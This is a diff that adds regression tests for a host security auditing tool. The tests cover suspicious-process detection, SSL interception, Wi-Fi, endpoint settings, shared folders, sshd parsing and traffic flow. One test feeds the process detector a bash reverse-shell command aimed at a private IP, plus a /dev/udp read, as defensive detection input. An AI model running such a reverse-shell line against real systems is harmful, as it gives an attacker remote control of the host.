@@ -1968,5 +1968,234 @@ class TestTrafficFlowAudit(unittest.TestCase):
         self.assertIn("[FLOW] TCP OUT curl", rendered)
 
 
+class TestSection1RegressionFixes(unittest.TestCase):
+    def test_suspicious_processes_dev_tcp_mdns_and_inbound_only(self):
+        from secuditor.suspicious_processes import SuspiciousProcessesAudit
+
+        compiled = dict(
+            SuspiciousProcessesAudit._compile_cmd_patterns(
+                SuspiciousProcessesAudit._POSIX_CMD_PATTERNS
+            )
+        )
+        self.assertIsNotNone(compiled["/dev/tcp/"].search("bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"))
+        self.assertIsNotNone(compiled["/dev/udp/"].search("cat < /dev/udp/10.0.0.1/53"))
+        self.assertIn("mdnsresponder", SuspiciousProcessesAudit._POSIX_KNOWN_SYSTEM)
+
+    def test_ssl_interception_ip_san_and_proxy_parsing(self):
+        from secuditor import ssl_interception as ssl_mod
+
+        self.assertFalse(hasattr(ssl_mod, "PUBLIC_CAS"))
+        audit = ssl_mod.SSLInterceptionAudit()
+        self.assertTrue(audit._host_matches_pattern("1.1.1.1", "1.1.1.1"))
+        self.assertTrue(audit._host_matches_pattern("2606:4700:4700::1111", "2606:4700:4700:0:0:0:0:1111"))
+        self.assertIsNone(audit._parse_proxy_host_port("socks5://127.0.0.1:9050"))
+        self.assertEqual(
+            audit._parse_proxy_host_port("http=http://p1:8080;https=http://p2:8443"),
+            ("p2", 8443),
+        )
+
+    def test_suspicious_proxy_linux_empty_path_signature(self):
+        from secuditor.suspicious_proxy import SuspiciousProxyAudit
+
+        audit = SuspiciousProxyAudit()
+        audit.system = "Linux"
+        self.assertEqual(audit._get_binary_signature(""), ("Not Applicable", ""))
+
+    def test_wifi_macos_disconnected_redacted_owe_and_band(self):
+        import json
+        from secuditor.wifi_security import WifiSecurityAudit
+
+        audit = WifiSecurityAudit()
+        audit.system = "Darwin"
+        payload = json.dumps({
+            "SPAirPortDataType": [{
+                "spairport_airport_interfaces": [{
+                    "_name": "en0",
+                    "spairport_status_information": "spairport_status_not_connected",
+                    "spairport_current_network_information": {
+                        "_name": "CorpNet",
+                        "spairport_security_mode": "spairport_security_mode_wpa2_wpa3_enterprise",
+                        "spairport_network_bssid": "AA:BB:CC:DD:EE:FF",
+                        "spairport_signal_noise": "-55 dBm / -90 dBm",
+                        "spairport_network_rate": "866 Mbps",
+                    },
+                    "spairport_airport_other_local_wireless_networks": [
+                        {
+                            "_name": "<redacted>",
+                            "spairport_security_mode": "",
+                            "spairport_network_bssid": "00:11:22:33:44:55",
+                            "spairport_network_channel": "36 (5 GHz, 80 MHz)",
+                        },
+                        {
+                            "_name": "<redacted>",
+                            "spairport_security_mode": "spairport_security_mode_enhanced_open",
+                            "spairport_network_bssid": "66:77:88:99:AA:BB",
+                            "spairport_network_channel": "149 (5 GHz, 80 MHz)",
+                        },
+                    ],
+                }]
+            }]
+        })
+        with patch.object(audit, "_run", return_value=payload):
+            report = audit._collect_macos()
+
+        self.assertEqual(report["interfaces"][0]["state"], "Disconnected")
+        self.assertTrue(report["location_blocked"])
+        self.assertEqual(report["current_connections"][0]["auth"], "WPA2/WPA3-Enterprise")
+        self.assertEqual(report["current_connections"][0]["tx_mbps"], 866.0)
+        self.assertEqual(report["networks"][0]["auth"], "Unknown")
+        self.assertEqual(report["networks"][0]["band"], "5 GHz")
+        self.assertEqual(report["networks"][1]["auth"], "OWE (Enhanced Open)")
+        self.assertEqual(report["warnings"], [])
+        cur_view = audit.filter_view(report, view="current")
+        self.assertIn("Location privacy", audit.format_report(cur_view))
+
+    def test_endpoint_macos_gatekeeper_timemachine_and_summary(self):
+        from secuditor.endpoint_security import SecuritySettingsAudit
+        from secuditor.summary_report import build_summary_report
+
+        audit = SecuritySettingsAudit()
+        audit.system = "Darwin"
+
+        def fake_res(args, **_kwargs):
+            if args == ["spctl", "--status"]:
+                return (1, "assessments disabled\n", "")
+            if args == ["tmutil", "destinationinfo"]:
+                return (0, "Name : BackupDisk\n", "")
+            return None
+
+        with (
+            patch("secuditor.endpoint_security.run_command_result", side_effect=fake_res),
+            patch.object(audit, "_run", return_value=None),
+            patch("psutil.process_iter", return_value=[]),
+            patch("os.path.exists", return_value=False),
+        ):
+            checks = audit._macos_audit()
+
+        self.assertEqual(checks["Gatekeeper"], "Disabled")
+        self.assertEqual(checks["Time Machine Backups"], "Configured")
+
+        summary = build_summary_report({
+            "endpoint_security": {"platform": "Darwin", "checks": checks},
+        })
+        by_el = {r["element"]: r for r in summary["rows"]}
+        self.assertEqual(by_el["Elevation Prompt"]["result"], "Fail")
+        self.assertEqual(by_el["System Restore"]["result"], "Pass")
+
+        # Linux MAC Unknown -> N/A; vendor with 'off' doesn't false-Fail
+        lin_summary = build_summary_report({
+            "endpoint_security": {
+                "platform": "Linux",
+                "checks": {
+                    "Endpoint Protection": [],
+                    "Mandatory Access Control": "Unknown",
+                    "Host-based Firewall": "OffshoreFW (Unknown)",
+                },
+            },
+        })
+        lin_el = {r["element"]: r for r in lin_summary["rows"]}
+        self.assertEqual(lin_el["Endpoint Protection"]["result"], "N/A")
+        self.assertEqual(lin_el["Host-based Firewall"]["result"], "N/A")
+
+        # Windows Remote Access 'Unknown Risk' -> N/A
+        win_summary = build_summary_report({
+            "remote_access": {
+                "platform": "Windows",
+                "checks": {"WinRM": "Enabled, Unknown Risk (Exposure unknown)"},
+            },
+        })
+        win_el = {r["element"]: r for r in win_summary["rows"]}
+        self.assertEqual(win_el["WinRM Service"]["result"], "N/A")
+
+    def test_shared_folders_admin_share_and_macos_nested_blocks(self):
+        from secuditor.shared_folders import SharedFoldersAudit
+
+        self.assertTrue(SharedFoldersAudit._is_builtin_admin_share("C$"))
+        self.assertTrue(SharedFoldersAudit._is_builtin_admin_share("ADMIN$"))
+        self.assertFalse(SharedFoldersAudit._is_builtin_admin_share("Finance$"))
+
+        audit = SharedFoldersAudit()
+        audit.system = "Darwin"
+        sharing_out = (
+            "name:\tPublicDrop\n"
+            "path:\t/Users/Shared/Drop\n"
+            "\tafp: {\n\t\tname:\tPublicDrop\n\t\tshared:\t0\n\t\tguest access:\t0\n\t}\n"
+            "\tsmb: {\n\t\tname:\tPublicDrop\n\t\tshared:\t1\n\t\tguest access:\t1\n\t}\n\n"
+            "name:\tDisabledShare\n"
+            "path:\t/Users/Shared/Off\n"
+            "\tafp: {\n\t\tshared:\t0\n\t}\n"
+            "\tsmb: {\n\t\tshared:\t0\n\t}\n"
+        )
+        with (
+            patch.object(audit, "_run", return_value=sharing_out),
+            patch.object(audit, "_posix_path_permissions", return_value=(["POSIX mode: 0o755"], False)),
+        ):
+            shares = audit._macos_shares()
+
+        self.assertEqual(len(shares), 1)
+        self.assertEqual(shares[0]["name"], "PublicDrop")
+        self.assertEqual(shares[0]["protocol"], "SMB")
+        self.assertTrue(shares[0]["everyone_accessible"])
+
+    def test_sshd_first_wins_gateway_ssl_fallback_and_system_lspci(self):
+        import ssl
+        import tempfile
+        import urllib.error
+        from secuditor.gateway_discovery import GatewayDiscoveryAudit
+        from secuditor.remote_access import RemoteAccessAudit
+        from secuditor.system_settings import SystemSettingsAudit
+        from secuditor.traffic_flow import TrafficFlowAudit
+
+        # 1. sshd_config first-wins + stops at Match
+        with tempfile.TemporaryDirectory() as tmpdir:
+            cfg = os.path.join(tmpdir, "sshd_config")
+            with open(cfg, "w", encoding="utf-8") as fh:
+                fh.write("PermitRootLogin no\nPermitRootLogin yes\nMatch User admin\nPermitRootLogin yes\n")
+            parsed = RemoteAccessAudit._parse_sshd_config(cfg)
+            self.assertEqual(parsed["permitrootlogin"], "no")
+
+        # 2. gateway_discovery get_external_ip retries on URLError(ssl.SSLError) & TTL fallback without MAC
+        gw = GatewayDiscoveryAudit()
+        self.assertEqual(gw.lookup_vendor(None, ping_reply="TTL=64"), "Likely Linux/Unix device")
+        calls = []
+
+        class FakeResp:
+            def __enter__(self):
+                return self
+
+            def __exit__(self, *_a):
+                return False
+
+            def read(self, _n=-1):
+                return b"203.0.113.5"
+
+        def fake_urlopen(_req, timeout=None, context=None):
+            calls.append(context)
+            if len(calls) == 1:
+                raise urllib.error.URLError(ssl.SSLError("cert verify failed"))
+            return FakeResp()
+
+        with patch("urllib.request.urlopen", side_effect=fake_urlopen):
+            ip = gw.get_external_ip()
+        self.assertEqual(ip, "203.0.113.5")
+        self.assertEqual(len(calls), 2)
+
+        # 3. system_settings 4-digit PCI domain lspci & removed dead method
+        self.assertFalse(hasattr(SystemSettingsAudit, "scan_network_adapters"))
+        sys_audit = SystemSettingsAudit()
+        sys_audit.system = "Linux"
+        with (
+            patch("shutil.which", return_value="/usr/bin/lspci"),
+            patch.object(sys_audit, "_run", return_value="0000:00:02.0 VGA compatible controller: NVIDIA Corporation AD104\n"),
+        ):
+            hw = sys_audit._hardware_details()
+        self.assertEqual(hw["gpu_manufacturer"], "NVIDIA")
+        self.assertTrue(hw["gpu_model"].startswith("NVIDIA Corporation"))
+
+        # 4. traffic_flow IPv6 bracketing & case-insensitive fe80 noise check
+        self.assertEqual(TrafficFlowAudit._fmt_endpoint("2001:db8::1", 443), "[2001:db8::1]:443")
+        self.assertTrue(TrafficFlowAudit._is_noise_ip_or_port("FE80::1", 50000, 443))
+
+
 if __name__ == "__main__":
     unittest.main()
